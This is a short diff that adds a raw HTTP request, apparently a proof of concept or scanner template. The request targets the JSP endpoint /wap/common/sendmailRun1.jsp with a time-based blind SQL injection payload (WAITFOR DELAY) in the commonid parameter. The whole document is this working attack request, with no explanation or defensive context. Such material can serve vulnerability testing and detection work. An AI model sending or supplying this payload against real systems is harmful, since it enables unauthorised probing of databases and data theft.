@@ -1,0 +1,5 @@
+GET /wap/common/sendmailRun1.jsp?commonid=1%27%3BWAITFOR+DELAY+%270%3A0%3A8%27--%2Bq HTTP/1.1
+Host: 
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,/;q=0.8
+Accept-Language: en-US,en;q=0.5
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36
